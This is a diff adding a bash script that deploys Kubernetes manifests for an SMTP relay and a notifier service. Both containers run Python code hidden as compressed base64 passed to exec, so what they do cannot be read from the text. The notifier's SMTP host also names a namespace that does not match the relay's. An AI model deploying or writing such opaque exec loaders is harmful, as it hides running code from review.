@@ -1,0 +1,141 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+kubectl apply --server-side --field-manager=notifications-deploy -f - <<YAML
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: mailer
+  labels:
+    team: messaging
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: smtp-relay
+  namespace: mailer
+  labels:
+    app.kubernetes.io/name: smtp-relay
+spec:
+  replicas: 2
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: smtp-relay
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: smtp-relay
+    spec:
+      terminationGracePeriodSeconds: 5
+      containers:
+      - name: smtp-relay
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-u", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNqNVF1v2jAUfe+vuLMUKdaCRdl4QcoD6pCoVDZG0odunVBIbsAisTPbAbFfPzt8FEqQ6ocoOrm+59yPE15WUhnIEoOGlxiA1AFoma7RaFQbVHcZ5lDIpV/qJR3cgT2V4sL4xNOgS1N1FBbJbgCeJuCBf8zETi9Cbt9Q9/gnBbLapJRpo3KH2GQvHa/seFnsjQfeZOBFvwgNwHEGkBe1XoWxqpHepUWiNYz9c4ksMgqTcoZ/a9RmnIisQHXQ6tSvGsTXWOQHtKkCUUEIDmVpwVGYeZJlCrX+3f1zimo+b3NeINsqbtBfkF6ve1Y4jKJJPAUrINu9qldB6OmuSiujLUX3hGxXNhG4St50uFNwgUctqiFz+Rzq04tAnoOQpom/zODOwl5aX6Bpmdm0Ltq1mlc+ZXVVobrOaiNtSKKM3nKzslX+fH6MCb0maW3IPSx2+K7626ra6GYP01a6fQ8/h3DfkgLCEBbk2zAekg8J/dL/CigycJzAbujdz6h1FMcmwifHy1pIm8WyG3r1wTmI2P2sMYPS7liyRMiVLK1t9jWGXtb4x61lsIcovdGO85W6NZN+F+T6UGJDvt/WgmuDgoslSAEDz5q9rnRjn6OBpWYoNlxJwZZobf70GMWj7/Ppj1lMArCJe31nzfdhz9Mono2Gk/ls9DR8cZGE2gIufBqvXC8tefwwjRrI94kNdb+TD9FSSzy2Y3B357lUuGl2+T/9tVeW')))"]
+        env:
+        - name: LISTEN_PORT
+          value: "2525"
+        - name: UPSTREAM_RELAY
+          value: smtp.sendgrid.net:587
+        ports:
+        - name: smtp
+          containerPort: 2525
+        readinessProbe:
+          tcpSocket:
+            port: smtp
+          initialDelaySeconds: 2
+          periodSeconds: 10
+        resources:
+          requests:
+            cpu: 20m
+            memory: 48Mi
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: smtp-relay
+  namespace: mailer
+  labels:
+    app.kubernetes.io/name: smtp-relay
+spec:
+  selector:
+    app.kubernetes.io/name: smtp-relay
+  ports:
+  - name: smtp
+    port: 25
+    targetPort: smtp
+---
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: notifications
+  labels:
+    team: messaging
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: notifier-config
+  namespace: notifications
+data:
+  SMTP_HOST: smtp-relay.mail.svc.cluster.local
+  SMTP_PORT: "25"
+  MAIL_FROM: orders@shop.acme.io
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: notifier
+  namespace: notifications
+  labels:
+    app.kubernetes.io/name: notifier
+spec:
+  replicas: 2
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: notifier
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: notifier
+    spec:
+      terminationGracePeriodSeconds: 5
+      containers:
+      - name: notifier
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-u", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNp9VG2L3DYQ/u5foQoOpMSYTcpBusHQhGx7gV5u2TWB0hSjtcdr5WTJleTbXEr/e2ds72bvckSwa2k0mpdnnhnd9c5HVqsIUXeQsjbGPgvg78Cn7HNwNmUupMwrW7suZaGLvdG7lMXWg6q13eMWHyZXN9uC5aibgb3T3tlsD1Hw7XWxLumOp4wbVynTuhC5TNY3G9LXNoon39A9vXl5yaVMtqsP71abJ+xfv3n/R/nb5uaadK3z0Jv7X+GL6noDWeU69FRDw4zbCwN3YFLWBQz52bPbg1wmDJeHCu3+y2PgyxMO2Wlj3UGcDvT31VnIhljJTAfXON+pKEgeeqhy3mljdIDK2TpwSTmTV7Q8e+foHk/4/9/Rezb05EBgRKOo9wQKQZ/VQ9cHgTpoqTFDaPPCDyCTHixBj3EvxvQOzt+CF3NGe+N2yrBZaRQdWm2A0eNJZfQzG3mez9XN6EO+f07ZL/KkF/39t0ejMR3bIxEyKpagAqeMSjaxwQ0xv5RMBRYePqWFmDGNhSevexBzGPJ7RVoBuWjrTmkjJg6k7C9eDSG6DvxF/aDU7OJxIi8WiwXmgkv+jdhvh91nqOKS/ekGz5yvASMJDIvVaN9B/cl/svQrWmVvw0+05fJBWMQjrm3jJrpF3ehKRe0s26lYtawGo7FzoMb7yg025nN6U+eURP6c0Hpo9ryeRxl8qaCPbDV+yAOiCcvvowHvnf9xOPesQQChfo2lMwY5hyXljyOazzQO8qmS/wwwQP0tg9FTzi/Ckl0EQlvE+x4EyKwsreqgLFFHnhGHWiYYgF68uJRJZVQI7ApLY5CrZ3Mme6sCXBXFegPoMsRZZWYE8bt25e+rQgQwzRlP6DjSo/TYfc4GEC8XC/l6uiB5iyMKfBBH2aFBGLKD19huO+5u5+rOE6LEJg4KKUm6OCPUma8eY0+eqD4yKETlIwKEQkwmIPr54yn1Zr0uP6422/c3H+hpDXc0G36Mv0xOIzYrxp1AR2gun7o9xWEFHTobR0I2RiFkco5rcTRA4G5HmRAcI3i1eLXAAI5AT/olNiaQikz+B0Wx6+E=')))"]
+        env:
+        - name: APP_VERSION
+          value: "3.2.5"
+        envFrom:
+        - configMapRef:
+            name: notifier-config
+        ports:
+        - name: http
+          containerPort: 8080
+        readinessProbe:
+          httpGet:
+            path: /healthz
+            port: http
+          initialDelaySeconds: 2
+          periodSeconds: 10
+        resources:
+          requests:
+            cpu: 20m
+            memory: 48Mi
+YAML
